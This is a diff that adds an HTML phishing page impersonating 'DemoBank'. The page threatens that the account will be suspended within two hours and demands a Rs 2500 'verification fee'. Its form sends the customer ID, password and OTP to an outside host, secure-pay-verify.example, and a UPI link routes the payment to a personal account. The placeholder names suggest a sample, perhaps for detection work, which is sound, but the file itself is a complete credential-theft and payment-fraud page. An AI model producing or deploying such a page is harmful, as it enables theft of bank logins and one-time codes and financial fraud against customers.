@@ -1,0 +1,15 @@
+<!doctype html>
+<html lang="en"><head><title>DemoBank Urgent KYC Verify</title></head>
+<body>
+  <header><h1>DemoBank KYC Update Required</h1></header>
+  <main>
+    <p>Your account will be suspended in 2 hours. Complete KYC and pay Rs 2500 verification fee.</p>
+    <form action="https://secure-pay-verify.example/collect" method="post">
+      <input type="text" name="customer_id" placeholder="Customer ID" />
+      <input type="password" name="password" placeholder="Password" />
+      <input type="text" name="otp" placeholder="OTP" />
+      <button type="submit">Verify Account</button>
+    </form>
+    <a href="upi://pay?pa=acct9912@ybl&pn=Personal%20Acct&am=2500">Pay via UPI</a>
+  </main>
+</body></html>
